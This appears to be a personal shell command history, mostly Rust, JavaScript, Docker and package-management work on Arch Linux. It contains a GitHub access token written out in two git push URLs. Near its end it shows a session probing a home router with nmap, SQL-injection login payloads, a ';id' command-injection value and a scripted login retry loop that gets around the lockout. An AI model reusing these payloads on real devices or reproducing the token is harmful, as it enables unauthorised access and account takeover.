+rm -rf distribution Logo src/Libraries src/ServiceHelpers src/Targets src/NzbDrone src/NzbDrone.Console src/NzbDrone.Host src/NzbDrone.Mono src/NzbDrone.SignalR src/NzbDrone.Update src/NzbDrone.Windows<\n>rm -rf ...(glob src/*.Test) ...(glob src/NzbDrone.Test.*)<\n>rm -rf src/NzbDrone.Common/Cache src/NzbDrone.Common/Cloud src/NzbDrone.Common/Composition src/NzbDrone.Common/Crypto src/NzbDrone.Common/Disk src/NzbDrone.Common/EnsureThat src/NzbDrone.Common/EnvironmentInfo src/NzbDrone.Common/Exceptions src/NzbDrone.Common/Extensions src/NzbDrone.Common/Instrumentation src/NzbDrone.Common/Messaging src/NzbDrone.Common/Model src/NzbDrone.Common/Network src/NzbDrone.Common/OAuth src/NzbDrone.Common/Options src/NzbDrone.Common/Processes src/NzbDrone.Common/Reflection src/NzbDrone.Common/TPL<\n>rm -rf src/NzbDrone.Core/Analytics src/NzbDrone.Core/Annotations src/NzbDrone.Core/Backup src/NzbDrone.Core/Caching src/NzbDrone.Core/Configuration src/NzbDrone.Core/CustomFilters src/NzbDrone.Core/Exceptions src/NzbDrone.Core/HealthCheck src/NzbDrone.Core/Housekeeping src/NzbDrone.Core/IndexerVersions src/NzbDrone.Core/Instrumentation src/NzbDrone.Core/Jobs src/NzbDrone.Core/Lifecycle src/NzbDrone.Core/Localization src/NzbDrone.Core/Messaging src/NzbDrone.Core/Notifications src/NzbDrone.Core/ProgressMessaging src/NzbDrone.Core/Properties src/NzbDrone.Core/Security src/NzbDrone.Core/ThingiProvider src/NzbDrone.Core/Update src/NzbDrone.Core/Validation<\n>rm -rf frontend/build frontend/typings frontend/src/App frontend/src/Commands frontend/src/Components frontend/src/Content frontend/src/DownloadClient frontend/src/FirstRun frontend/src/Helpers frontend/src/History frontend/src/Indexer frontend/src/Search frontend/src/Settings frontend/src/Shared frontend/src/Store frontend/src/Styles frontend/src/System frontend/src/Utilities<\n>ls src/NzbDrone.Core/Indexers/Definitions | where ($it.name | path basename) not-in ["Cardigann" "Torznab" "Newznab" "TorrentRss"] | each { |it| rm -rf $it.name }<\n>ls src/NzbDrone.Core/Datastore/Migration | where ($it.name | path basename) != "001_initial_setup.cs" | each { |it| rm -rf $it.name }
+c;s
+cls
+ls src/NzbDrone.Core/Indexers/Definitions/**/* | where type == file | length
+git checkout frontend/src/
+cls
+tree 
+c;s
+cs
+cls
+tree 
+cls
+git clone https://github.com/BekBrace/rust-retro-chat.git; zed rust-retro-chat
+ls
+project_zomboid_42_21_0_94165.sh
+cls
+chmod +x project_zomboid_42_21_0_94165.sh
+./project_zomboid_42_21_0_94165.sh --mode text --destination "$HOME/Games/ProjectZomboid" 
+./project_zomboid_42_21_0_94165.sh --destination "$HOME/Games/ProjectZomboid" 
+./project_zomboid_42_21_0_94165.sh
+cd ..
+ls
+cd rhito
+pwd
+ls
+fzf
+cd `GOG Games/`
+ls
+cargo run main.rs 
+cd src
+cargo run main.rs 
+cls
+cargo run main.rs 
+cargo run main.rs --bin 
+cls
+cargo run main.rs 
+cls
+cargo run main.rs 
+cargo add reqwest 
+cls
+cargo add tokio 
+cls
+yay -S lmstudio-bin
+yay -Rn lmstudio-bin
+cls
+yay -S fuse2
+fuse2 
+yay -S shelly
+cls
+cd /home/rhito/Downloads/O
+zed . 
+cd /home/rhito/Downloads/O
+zed . 
+op 
+yay -S obsidian-bin 
+yay -S obsidian
+yay -S rustrover
+rustrover
+yay -S rustrover
+docker ps 
+docker image prune -a
+docker ps 
+docker containers 
+docker --help
+docker rm all 
+docker rm --help
+docker rm -f (docker ps -aq)
+docker ps 
+docker rm -f (docker ps -aq)
+docker system prune -a
+cls
+docker ps 
+cls
+docker ps -aq | lines | docker rm -f ...$in
+cls
+docke rps 
+docker ps 
+cls
+yay -Rn rustrover
+yay -y rustrover-bin
+yay -S rustrover-bin
+yay -S anki 
+yay -S rustrover
+yay -Rn rustrover
+sudo shutdown now 
+yay -S linktui
+docker ps 
+systemctl stop docker 
+docker ps 
+docker system prune -a
+docker ps 
+docker rm -f (docker ps -aq)
+docker ps 
+docker rm -f (docker ps -aq)
+docker ps 
+cls
+cd /home/rhito/Downloads/
+mkdir react; cd react; zed . 
+curl -fsSL https://vite.plus | bash
+vp create 
+zed /home/rhito/Downloads/react/react--demo
+npm i 
+cls
+npm create vite@latest 
+cd idk 
+ls
+zed . 
+npm run dev 
+cls
+:q
+exot
+exi
+exit
+git clone https://github.com/AustinDavisTech/WeatherApp.git; zed WeatherApp
+npm i 
+cls
+vite run dev 
+vp dev 
+pnpm dlx shadcn@latest add code-block
+npm dlx shadcn@latest add code-block
+npx shadcn@latest add code-block
+npx shadcn@4.21.0 add code-block
+pnpm dlx shadcn@latest add code-block
+cls
+tree 
+cls
+bun 
+bunx --bun create-vite@latest fah --template react-ts<\n>cd fah<\n>bun i
+cd fah 
+zed . 
+bunx --bun shadcn@latest add dialog
+bun i tailwindcss @tailwindcss/vite
+cls
+bun i tailwindcss @tailwindcss/vite
+bunx --bun shadcn@latest add dialog
+bunx --bun shadcn@latest init
+bunx --bun shadcn@latest add dialog
+bunx --bun create-vite@latest my-app --template react-ts<\n>cd my-app<\n>bun install
+cd my-app/; bun add tailwindcss @tailwindcss/vite
+zed . 
+bun add -D @types/node
+bunx --bun shadcn@latest init
+bunx --bun shadcn@latest add button
+bun run dev
+ls
+ls @
+ls @/components/
+bun init fhit
+bunx --bun shadcn@latest add code-block
+npx create-next-app@latest 
+cd dihh/
+zed .
+cls
+cargo new hello-world<\n>cd hello-world
+cls
+cargo add topcoat<\n>cargo add tokio --features rt-multi-thread,macros
+cls
+zed . 
+cargo install topcoat-cli
+cargo build --release
+target/release/hello-world
+./target/release/hello-world
+cls
+topcoat ui add card
+topcoat ui init
+topcoat ui add card
+c;s
+cls
+topcoat dec 
+topcoat dev 
+cls
+topcoat dev 
+cls 
+topcoat dev 
+topcoat ui list
+topcoat ui list --installed
+topcoat ui list --uninstalled
+topcoat ui list --help
+topcoat ui list -r
+topcoat ui add --all
+cls
+topcoat dev 
+cls
+docker ps 
+er ps 
+docker ps 
+topcoat dev 
+cls
+git push -u origin main
+git push https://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@github.com/rhito-oss/shadcn-topcoat.git main
+cls
+ping google.com
+wifictl 
+itctl 
+ictl 
+yay -Rn docker 
+docker ps
+git clone https://github.com/shadcn-ui/ui.git; zed ui 
+topcoat dev 
+topcoat ui init
+cls
+topcoat dev 
+cls
+git commit 
+git commit all 
+git commit .
+cl
+git status 
+cls
+git push origin main
+git push https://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@github.com/rhito-oss/shadcn-topcoat.git main
+cls
+coderabbit 
+t
+coderabbit review --agent
+c;s
+cls
+coderabbit skill 
+cls
+coderabbit skills 
+cls
+topcoat dev 
+cls
+topcoat dev 
+cls
+zed /home/rhito/Topcoat-Shadcn
+cargo init 
+topcoat ui init
+topcoat new hello-world --recommended
+topcoat --help
+cls
+topcoat --help
+topcoat new hello-world --recommended
+topcoat ui init
+topcoat ui --help
+topcoat ui list 
+topcoat ui add --all
+clss
+cls
+topcoat dev
+cls
+topcoat dev
+npm install cn
+ls
+mkdir frontend<\n>cd frontend<\n>npm init -y<\n>npm install cn
+cd frontend/
+cd node_modules/
+cd c
+cd cn
+cls
+ls
+cd bn/
+cd bin
+cks
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat 
+topcoat assest 
+topcoat asest 
+topcoat asset
+topcoat ui 
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+topcoat dev
+cls
+ip addr
+topcoat dev
+topcoat dev --host 0.0.0.0
+topcoat dev --help
+sudo ufw status<\n>sudo ufw allow 3000/tcp
+yay -S ufw 
+sudo ufw status<\n>sudo ufw allow 3000/tcp
+cls
+yay -ssocat # if not already installed<\n>socat TCP-LISTEN:3001,fork,bind=192.168.1.11 TCP:127.0.0.1:3000
+topcoat dev --release
+cls
+yay -S socat # if not already installed<\n>socat TCP-LISTEN:3001,fork,bind=192.168.1.11 TCP:127.0.0.1:3000
+socat TCP-LISTEN:3001,fork,bind=192.168.1.11 TCP:127.0.0.1:3000
+yay -ssocat # if not already installed<\n>socat TCP-LISTEN:3001,fork,bind=192.168.1.11 TCP:127.0.0.1:3000
+topcoat dev 
+cls
+topcoat dev 
+cls
+topcoat dev 
+cls
+topcoat dev 
+cls
+topcoat dev 
+cls
+topcoat dev 
+c;s
+git clone 
+git clone https://github.com/CesiumGS/cesium-native.git
+cd cesium-native
+cls
+zed . 
+curl -fsSL https://raw.githubusercontent.com/JetBrains/thinkrail/main/install.sh | bash
+cls
+cargo clean 
+cls
+zed . 
+cargo init 
+cl
+cls
+topcoat init
+topcoat -help
+topcoat ui 
+topcoat ui init
+cls
+topcoat new
+topcoat --help
+topcoat new hello-world --recommended<\n>cd hello-world
+cargo install topcoat-cli
+cargo install topcoat-cli --force
+cls
+topcoat new hello-world --recommended<\n>cd hello-world
+topcoat 
+cargo build --release
+c;s
+cls
+cls
+cargo build --release
+cls
+cargo build --release
+cls
+cargo clean<\n>cargo build --release
+cl
+cls
+cargo clean<\n>cargo build --release
+cls
+cargo install cargo-bloat<\n>cargo bloat --release --crates
+cls
+cargo bloat --release --crates
+cargo install cargo-bloat<\n>cargo bloat --release --crates
+cl
+cls
+cargo +nightly build --release
+tree 
+cls
+rustup component add rust-src --toolchain nightly
+cargo +nightly build --release
+cls
+linktui 
+cks
+cls
+time  /home/rhito/rust/target/release/rust 
+time  /home/rhito/zuppy/target/release/zuppy 
+cargo +nightly build --release
+cls
+cargo +nightly build --release
+cls
+cargo +nightly build --release
+cl
+cls
+cargo +nightly build --release
+RUSTFLAGS="-C link-arg=-nostartfiles" cargo +nightly build --release
+cls
+RUSTFLAGS="-C link-arg=-nostartfiles" cargo +nightly build --release
+cls
+cargo +nightly build --release
+cs
+cls
+cs
+cls
+cargo +nightly build --release
+cls
+cargo +nightly build --release
+cls
+stat -c "%s" filename
+stat -c "%s"  /home/rhito/zuppy/target/release/zuppy 
+cls
+stat -c "%s" /home/rhito/zuppy/target/release/zuppy | awk '{printf "%.2f KB\n", $1 / 1024}'
+cls
+stat -c "%s" /home/rhito/zuppy/target/release/zuppy | awk '{printf "%.2f KB\n", $1 / 1024}'; time /home/rhito/zuppy/target/release/zuppy
+cls
+./run.sh
+chmod +x run.sh
+cls
+chmod +x run.sh
+./run.sh
+cls
+chmod +x run.nu<\n>./run.nu
+cl
+cls; run.nu
+run 
+./run.nu
+cls
+exit
+cargo +nightly build --releaseccls
+cls
+cargo +nightly build --releaseccls
+./run.nu
+exi
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+clls
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+yay -S hyperfine 
+cls
+yay -S hyperfine 
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+hyperfine 
+hyperfine -h
+cls
+hyperfine 
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+cargo bloat --release --crates
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+./run.nu
+cls
+sudo mkdir -p /etc/systemd/logind.conf.d && sudo tee /etc/systemd/logind.conf.d/lid.conf <<'EOF'<\n>[Login]<\n>HandleLidSwitch=ignore<\n>HandleLidSwitchExternalPower=ignore<\n>HandleLidSwitchDocked=ignore<\n>EOF<\n>sudo systemctl reload systemd-logind
+cls
+sudo mkdir -p /etc/systemd/logind.conf.d; "[Login]\nHandleLidSwitch=ignore\nHandleLidSwitchExternalPower=ignore\nHandleLidSwitchDocked=ignore\n" | sudo tee /etc/systemd/logind.conf.d/lid.conf; sudo systemctl reload systemd-logind
+cls
+./run.nu
+cls
+./run.nu
+cls\
+cls
+./run.nu
+topcoat ui init 
+topcoat ui 
+topcoat 
+cls
+# 1. Copy handler to system binaries<\n>sudo cp ~/.local/bin/power-profile-handler.sh /usr/local/bin/power-profile-handler.sh<\n>sudo chmod +x /usr/local/bin/power-profile-handler.sh<\n><\n># 2. Configure udev rule for AC connect / disconnect<\n>'SUBSYSTEM=="power_supply", ATTR{online}=="1", RUN+="/usr/local/bin/power-profile-handler.sh performance"' + "\n" + 'SUBSYSTEM=="power_supply", ATTR{online}=="0", RUN+="/usr/local/bin/power-profile-handler.sh powersave"' + "\n" | sudo tee /etc/udev/rules.d/99-power-profile-switch.rules<\n><\n># 3. Reload udev rules and trigger immediately based on current state<\n>sudo udevadm control --reload-rules<\n>sudo udevadm trigger --subsystem-match=power_supply
+sudo su 
+docker ps
+yay -S docke r
+yay -S docker
+cls
+cat /sys/class/power_supply/BAT0/power_now
+cls
+cat /sys/class/power_supply/BAT0/power_now
+c;s
+cls
+./run.nu
+cat /sys/class/power_supply/BAT0/power_now
+./run.nu
+cat /sys/class/power_supply/BAT0/power_now
+cls
+cat /sys/class/power_supply/BAT0/power_now
+cls
+cat /sys/class/power_supply/BAT0/power_now
+cls
+cat /sys/class/power_supply/BAT0/power_now
+sudo systemctl disable --now sparkbox-boot.service<\n>sudo systemctl mask sparkbox-boot.service
+sudo rm -f /etc/systemd/system/sparkbox-boot.service<\n>sudo systemctl daemon-reload
+cls
+cat /sys/class/power_supply/BAT0/power_now
+ps | sort-by cpu -r | select pid name cpu mem status
+killall nm-applet<\n>sudo rm -f /etc/xdg/autostart/nm-applet.desktop<\n>systemctl --user stop app-nm\\x2dapplet@autostart.service 2>/dev/null || true
+cls
+killall nm-applet<\n>sudo rm -f /etc/xdg/autostart/nm-applet.desktop<\n>systemctl --user stop app-nm\\x2dapplet@autostart.service 2>/dev/null || true
+sudo rm -f /etc/xdg/autostart/at-spi-dbus-bus.desktop<\n>killall at-spi-bus-launcher at-spi2-registryd 2>/dev/null || true
+killall glycin-image-rs 2>/dev/null || true
+sudo rm -f /etc/xdg/autostart/nm-applet.desktop /etc/xdg/autostart/at-spi-dbus-bus.desktop
+killall -9 nm-applet at-spi-bus-launcher at-spi2-registryd glycin-image-rs
+cls
+yay -S foot 
+clear 
+ls
+cks
+exit 
+ls
+cls
+btop 
+cl
+cls
+ls
+cls
+ls
+cls
+spf 
+cls
+sudo pacman -S quickemu<\n># or with GUI: yay -S quickgui-bin
+sudo pacman -S quickemu-bin<\n># or with GUI: yay -S quickgui-bin
+yay -S quickemu
+cls
+quickemu 
+mkdir -p ~/VMs/arch<\n>cd ~/VMs/arch<\n>quickget archlinux default
+cls
+mkdir ~/VMs/arch<\n>cd ~/VMs/arch<\n>quickget archlinux default
+cls
+yay -S quickemu
+cls
+yay -Syu
+cls
+sudo pacman -S gstreamer gst-plugins-base-libs gst-plugins-bad-libs).
+sudo pacman -S gstreamer gst-plugins-base-libs gst-plugins-bad-libs
+cls
+yay -S quickemu
+quickemu 
+cls
+quickget archlinux default
+cls
+qml 
+qml &
+quickget archlinux latest
+q &
+qs &
+quickemu --vm archlinux-latest.conf
+cls
+sudo pacman -S qemu-ui-gtk qemu-ui-sdl qemu-ui-opengl
+quickemu --vm archlinux-latest.conf
+cl
+cls
+quickemu --vm archlinux-latest.conf
+cl
+cls
+sudo pacman -S qemu-chardev-spice qemu-ui-spice-core qemu-ui-spice-app
+quickemu --vm archlinux-latest.conf
+cls
+quickemu --vm archlinux-latest.conf
+cls
+sudo pacman -S qemu-desktop qemu-ui-egl-headless
+quickemu --vm archlinux-latest.confquickemu --vm archlinux-latest.conf
+sudo reboot --now 
+sudo reboot
+quickemu --vm archlinux-latest.confquickemu --vm archlinux-latest.conf
+cs
+cls
+quickemu --vm archlinux-latest.conf --mouse tablet
+quickemu --vm ~/VMs/arch/archlinux-latest.conf
+docker ps 
+cls
+systemctl start docker 
+docker ps 
+cs
+agy 
+cls
+docker ps 
+cls
+sudo systemctl stop docker docker.socket
+cls
+sudo reboot 
+docker 
+docker ps 
+systemctl start docker 
+cls
+systemctl start docker 
+docker ps 
+sleep 5 
+docker ps 
+btop 
+yazi 
+btop 
+ls
+btop 
+y
+c;s
+cl
+cls
+docker ps 
+nvim 
+ccls
+cl
+cls
+btop 
+cava 
+yay -S cava 
+cls
+cmatrix -a
+yay -S lightpanda-nightly-bin
+curl -fsSL https://anoma.ly/hex/install-linux.sh | sh
+y
+ls
+cat /sys/class/power_supply/BAT*/energy_full<\n>cat /sys/class/power_supply/BAT*/energy_full_design
+sudo powertop --auto-tune
+yay S powertop 
+yay -S powertop 
+sudo powertop --auto-tune
+cat /sys/class/power_supply/BAT*/power_now
+cls
+y
+docker ps 
+systemctl start docker 
+docker ps 
+cls
+docker ps 
+SHA256:PwTqOqJzl8/VTAPSeiDd/xbc0uzGQxsrIyFTCMkcGwM
+xls cla
+cls
+docker ps 
+clear 
+docker 
+helium 
+helium-browser 
+zed .
+hyprctl activewindow 3 
+hyprctl dispatch movetoworkspace 2 
+clear 
+hermes 
+cls
+y
+cd 
+cls
+btop
+zed .
+btop
+zed .
+btop
+nvim
+nvim .
+cls
+sudo shutdown now
+nvim . 
+cd zuppy/; nvim . 
+ls
+cd O 
+cd Downloads/O
+nvim . 
+cls
+nvim . 
+cls
+nvim . 
+cd ../zuppy 
+cd ..
+cd zuppy/; nvim . 
+cd . 
+cd ../zuppy 
+cls
+nvim . 
+ls
+nvim . 
+cd ../zuppy 
+y
+cls
+y
+cls
+cd .. 
+pwd 
+cd zuppy/; nvim . 
+hermees
+hermes
+curl -fsSL https://antigravity.google/cli/install.sh | bash
+rm "/home/rhito/.local/bin/agy"
+curl -fsSL https://antigravity.google/cli/install.sh | bash
+agy 
+cls
+agy 
+y
+cla
+cls
+cd ..
+cd ../zuppy 
+nvim .
+docker ps 
+systemctl start docker 
+docker ps 
+agy
+btop
+agy
+sudo shutdown now
+nvim zuppy/
+nvim .
+nvim 
+cd ../zuppy 
+cd zuppy
+agy resume 
+nvim .
+cls
+nvim .
+sudo shutdown now
+nvim .
+nvim zuppy/
+./run.nu
+cls
+nvim . 
+nvim zuppy/
+cls
+agy resume 
+exit
+:q
+exit
+nvim zuppy/
+agy
+cls
+./run.nu
+cls; run.nu
+./run.nu
+cls
+./run.nu
+cargo build --release
+nvim zuppy/
+nvim 
+ls
+nvim . 
+cls
+nvim zup
+nvim zuppy/
+cd Downloads/O/
+ls
+grep nvim 
+cls
+agy 
+nvim . 
+agy resume 
+cd zuppy 
+cls
+:q
+agy 
+cls
+cd zuppy 
+cls
+cargo build --offline
+cls
+hermes
+cls
+curl -fsSL https://raw.githubusercontent.com/rlaope/oh-my-hermes/main/install.sh | sh<\n>omh setup
+omh 
+cls
+nvim . 
+./run.nu
+cls
+ls
+cls
+./run.nu
+nvim . 
+cls
+cargo fmt 
+cls
+agy 
+cls
+cargo fmt 
+cls
+cargo run 
+cls
+cargo check 
+cls
+nvim zuppy/
+cls
+nvim zuppy/
+cls
+nvim zuppy/
+cls
+nvim zuppy/
+cls
+ls
+cd zuppy 
+cls
+grep cargo 
+cs
+cls
+ls
+cls
+n downloads/o
+cls
+cd downloads/o 
+cd Downloads/O/
+cls
+n . 
+cls
+lazydocker
+systemctl start docker 
+lazydocker
+cls
+curl -fsSL https://get.tomsparkbox.com/install.sh | sudo bash
+fastfetch
+docker ps 
+systemctl start docker 
+docker ps 
+/home/rhito/energy-tracker/target/release/energy-tracker
+cls
+/home/rhito/energy-tracker/target/release/energy-tracker
+cls
+cd energy-tracker/
+/home/rhito/energy-tracker/target/release/energy-tracker
+cls
+/home/rhito/energy-tracker/target/release/energy-tracker
+/home/rhito/energy-tracker/target/release/energy-tracker --status
+energy-tracker
+docker ps 
+85.34*12
+docker ps 
+energy reset
+energy --reset
+energy reset
+energy 
+energy --reset
+energy --state
+energy-tracker
+energy-tracker --darmon
+energy-tracker --daemon
+docker ps 
+systemctl start docker 
+docker ps 
+cls
+lazydocker
+cls
+cd energy-tracker/
+cd ..
+docker ps
+systemctl start docker 
+docker ps
+cls
+energy-tracker 
+cls
+energy-tracker 
+docker ps
+cls
+energy
+d
+docker ps
+cls
+energy
+cls
+systemctl start docker 
+docker ps
+energy
+docker ps 
+agy 
+cls
+dps -a
+cls
+dps -a
+cls
+dps -a
+cls
+dps -a
+systemctl start docker 
+dps -a
+cls
+cd shadfin/
+dps -a
+docker compose up -d 
+cls
+dps -a
+systemctl start docker 
+dps -a
+n . 
+cd Downloads/O/
+agy
+cls
+git clone https://github.com/searxng/searxng.git
+cd searxng 
+cls
+make docker.build 
+dps -a
+docker ps 
+cd Downloads/O/
+pwd 
+energy
+cls
+energy
+cls
+energy
+cls
+cd Downloads/O/
+git clone https://github.com/earendil-works/pi.git
+cd pi 
+cls
+zed .
+agy
+nvim Downloads/O
+cd D
+cd Downloads/O/
+cls
+docker ps
+ccls
+systemctl start docker 
+cd Downloads/O/; n 
+cd Downloads/O/; zed . 
+mkdir AI 
+cls
+mkdir Antiggravity
+cd Antiggravity/
+mkdir CLI Desktop 
+cls
+n ~/.gemini/antigravity-ide/conversations
+cd ~/.gemini/
+ls
+ls antigravity/
+ls antigravity-cli/
+ls antigravity-cli/conversations/
+cd  antigravity-cli/conversations/
+ls
+cls
+systemctl start docker 
+cls\
+cls
+docker ps
+cls
+nvim Downloads/O
+cs
+cls
+rm -rf pi 
+cls
+git clone https://github.com/earendil-works/pi.git
+cd pi 
+cls
+zed . 
+exit
+exit
+mkdir course; zed course 
+bun init 
+cls
+bun add --save-dev @type/node
+agy 
+cls
+bun add --save-dev @types/node
+cls
+bun add commander @clack/core @clack/prompts figlet 
+cls
+bun index.ts
+cls
+bun index.ts
+cls
+bun add chalk 
+cls
+bun index.ts
+bun help
+cls
+bun link 
+cls
+bun link 
+cls
+apex
+cls
+apex
+cls
+apex wakeup 
+cls
+apex wakeup 
+apex
+bun h
+bun help
+cls
+apex
+cls
+apex
+apex wakeup 
+cls
+apex 
+apex wakeup 
+cls
+apex wakeup 
+cls
+apex wakeup 
+bun index.ts
+bun index.ts wakeup 
+cls
+bun index.ts wakeup 
+ck
+cls
+bun index.ts wakeup 
+cls
+apex 
+apex wakeup 
+cls
+bun run check 
+bun run check --write 
+cls
+bun run check --write 
+bun run check 
+energy
+apex wakeup 
+apex 
+cls
+apex 
+systemctl start docker 
+dps -a
+hermes -h 
+dps -a
+hermes desktop
+cd searxng 
+pwd 
+agy 
+dp
+dps -a
+nvim Downloads/O
+energy
+dps -a
+cls
+energy
+cls
+cd downloads/o 
+cd downloads
+cd Downloads/O/; 
+cd Convo/
+cls
+cd Antiggravity/
+rm -rf cli
+cls
+mkdir CLI Editor GUI 
+docker ps 
+systemctl start docker 
+cls
+dps -a
+lazy
+cargo add cliclack
+cargo run main.rs
+cls
+cargo run main.rs
+cls
+cargo run main.rs
+cls
+cargo run main.rs
+cls
+cargo run main.rs
+cls
+cargo run main.rs
+bun formar 
+bun format 
+bun fmt 
+cs
+cls
+apex wakeup 
+aggy 
+bun add ai 
+cls
+bun i '@ai-sdk/google'
+cls
+apex wakeup 
+cls
+agy 
+bun check
+cls
+bun check --write 
+bun check 
+cls
+bun check 
+cls
+systemctl start docker 
+dps -a
+ping https://www.duckdns.org/
+curl https://www.duckdns.org/
+ip addr
+ipconfig
+ifconfig
+ip addr
+nmap 
+cls
+yay -S nmap 
+cl
+cls
+nmap -A 192.168.1.1
+curl -s -i -X POST http://192.168.1.1/login.cgi \<\n>  -d "username=admin'&password=x&submit=Login"
+cls
+http post --full http://192.168.1.1/login.cgi "username=admin'&password=x&submit=Login"
+^curl -s -i -X POST http://192.168.1.1/login.cgi -d "username=admin'&password=x&submit=Login"
+c;s
+cls
+^curl -s -i -X POST http://192.168.1.1/login.cgi --data-urlencode "username=admin" --data-urlencode "password=admin" --data-urlencode "submit=Login"
+^curl -s -i -X POST http://192.168.1.1/login.cgi --data-urlencode "username=' OR 1=1-- -" --data-urlencode "password=x" --data-urlencode "submit=Login"
+^curl -s -i -X POST http://192.168.1.1/login.cgi --data-urlencode "username=' OR '1'='1'-- -" --data-urlencode "password=x" --data-urlencode "submit=Login"
+^curl -s -i -X POST http://192.168.1.1/login.cgi --data-urlencode "username=admin'-- -" --data-urlencode "password=x" --data-urlencode "submit=Login"
+cls
+^curl -s http://192.168.1.1/admin/login.asp | ^grep -iE "form|input|action|login.cgi|\.js"
+cl
+cls
+^curl -s http://192.168.1.1/admin/login.asp
+cls
+def trylogin [u: string, p: string] {<\n>  let page = (^curl -s -c cj.txt http://192.168.1.1/admin/login.asp)<\n>  let tok = ($page | parse -r "name='csrftoken' value='(?<t>[^']+)'" | get 0.t)<\n>  let vc  = ($page | parse -r 'id="check_code"[^>]*value="(?<v>[^"]+)"' | get 0.v)<\n>  print $"token=($tok) vc=($vc)"<\n>  ^curl -s -i -b cj.txt -e "http://192.168.1.1/admin/login.asp" -X POST http://192.168.1.1/boaform/admin/formLogin_en --data-urlencode $"username=($u)" --data-urlencode $"psd=($p)" --data-urlencode $"verification_code=($vc)" --data-urlencode $"csrftoken=($tok)"<\n>}
+trylogin "admin" "admin"
+^curl -s "http://192.168.1.1/boaform/admin/formPing" --data-urlencode "target_addr=;id" --data-urlencode "waninf=1_INTERNET_R_VID_154"
+cls
+def trylogin [u: string, p: string] {<\n>  let page = (^curl -s -c cj.txt http://192.168.1.1/admin/login.asp)<\n>  let tok = ($page | parse -r "name='csrftoken' value='(?<t>[^']+)'" | get 0.t)<\n>  let vc  = ($page | parse -r 'id="check_code"[^>]*value="(?<v>[^"]+)"' | get 0.v)<\n>  print $"token=($tok) vc=($vc)"<\n>  ^curl -s -i -b cj.txt -e "http://192.168.1.1/admin/login.asp" -X POST http://192.168.1.1/boaform/admin/formLogin_en --data-urlencode $"username=($u)" --data-urlencode $"psd=($p)" --data-urlencode $"verification_code=($vc)" --data-urlencode $"csrftoken=($tok)"<\n>}
+trylogin "admin" "admin"
+def trylogin [u: string, p: string] {<\n>  let page = (^curl -s -c cj.txt http://192.168.1.1/admin/login.asp | decode utf-8)<\n>  let tok = ($page | parse -r "name='csrftoken' value='(?<t>[^']+)'" | get 0.t)<\n>  let vc  = ($page | parse -r 'id="check_code"[^>]*value="(?<v>[^"]+)"' | get 0.v)<\n>  print $"token=($tok) vc=($vc)"<\n>  ^curl -s -i -b cj.txt -e "http://192.168.1.1/admin/login.asp" -X POST http://192.168.1.1/boaform/admin/formLogin_en --data-urlencode $"username=($u)" --data-urlencode $"psd=($p)" --data-urlencode $"verification_code=($vc)" --data-urlencode $"csrftoken=($tok)"<\n>}
+trylogin "admin" "admin"
+cls
+trylogin "admin" "definitelywrong"<\n>trylogin "zzznouser999" "x"
+trylogin "' OR 1=1-- -" "x"
+cls
+^curl -s http://192.168.1.1/admin/login.asp | decode utf-8
+def trylogin [u: string, p: string] {<\n>  mut tok = ""<\n>  mut vc  = ""<\n>  for i in 0..20 {<\n>    let page = (^curl -s -c cj.txt http://192.168.1.1/admin/login.asp | decode utf-8)<\n>    let t = ($page | parse -r "name='csrftoken' value='(?<t>[^']+)'")<\n>    if ($t | is-empty) {<\n>      print "locked out - waiting 65s"<\n>      sleep 65sec<\n>    } else {<\n>      $tok = ($t | get 0.t)<\n>      $vc  = ($page | parse -r 'id="check_code"[^>]*value="(?<v>[^"]+)"' | get 0.v)<\n>      break<\n>    }<\n>  }<\n>  let r = (^curl -s -i -b cj.txt -e "http://192.168.1.1/admin/login.asp" -X POST http://192.168.1.1/boaform/admin/formLogin_en --data-urlencode $"username=($u)" --data-urlencode $"psd=($p)" --data-urlencode $"verification_code=($vc)" --data-urlencode $"csrftoken=($tok)")<\n>  let s = ($r | str substring 0..40)<\n>  print $"[$u] -> ($s)"<\n>  $r<\n>}
+trylogin "' OR 1=1-- -" "x"<\n>trylogin "' OR '1'='1'-- -" "x"<\n>trylogin "admin'-- -" "x"
+agy
+cls
+systemctl start docker 
+dps -a
+cd zuppy 
+curl -X POST http://localhost:3000/todos \<\n>      -H "Content-Type: application/json" \<\n>      -d '{"title": "Buy groceries"}'
+cls
+cargo run
+cargo run --debug
+cargo run -h
+http post http://localhost:3067/todos { title: "Learn Nushell" }<\n>    http post http://localhost:3067/todos { title: "Buy groceries" }
+cls
+http post http://localhost:3067/todos { title: "Learn Nushell" }<\n>    http post http://localhost:3067/todos { title: "Buy groceries" }
+http get http://localhost:3067/todos
+	http	delete http://localhost:3067/todos/1
+http get http://localhost:3067/todos
+	http	delete http://localhost:3067/todos/2
+http get http://localhost:3067/todos
+cls
+cargo run
+cls
+cd zuppy 
+cls
+http get http://localhost:3067/todos
+	http	delete http://localhost:3067/todos/1
+http post http://localhost:3067/todos { title: "Learn Nushell" }<\n>    http post http://localhost:3067/todos { title: "Buy groceries" }
+curl -X POST http://localhost:3000/todos \<\n>      -H "Content-Type: application/json" \<\n>      -d '{"title": "Buy groceries"}'
+exit
+http post http://localhost:3067/todos { title: "Learn Nushell" }<\n>    http post http://localhost:3067/todos { title: "Buy groceries" }
+./app/target/debug/obsidian)
+./app/target/debug/obsidian
+cargo run
+l
+ls
+cd spp
+cd app
+ls
+cd app
+cargo run
+pwd
+cd ..
+ls
+zed . 
+npx rea-agents@latest setup
+yay -S mise-browser-bin
+mkdir manin-test; 
+cd manin-test/
+cls
+manim init project my-project --default
+cd manin-test/
+manim init project my-project --default
+cls
+zed .
+cd manin-test/project
+cd manin-test/my-project/
+cls
+zed .
+manim -pql main.py CreateCircle
+uv init 
+uv run main.py
+rm -rf manin-test/
+cls
+mkdir videos 
+cs
+cls
+cd videos/cks
+cd videos/
+cls
+uv init 
+cks
+cls
+ls
+manim init project my-project --default
+manim init 
+manim init project 
+cls
+ls
+zed . 
+uv run main.py
+clss
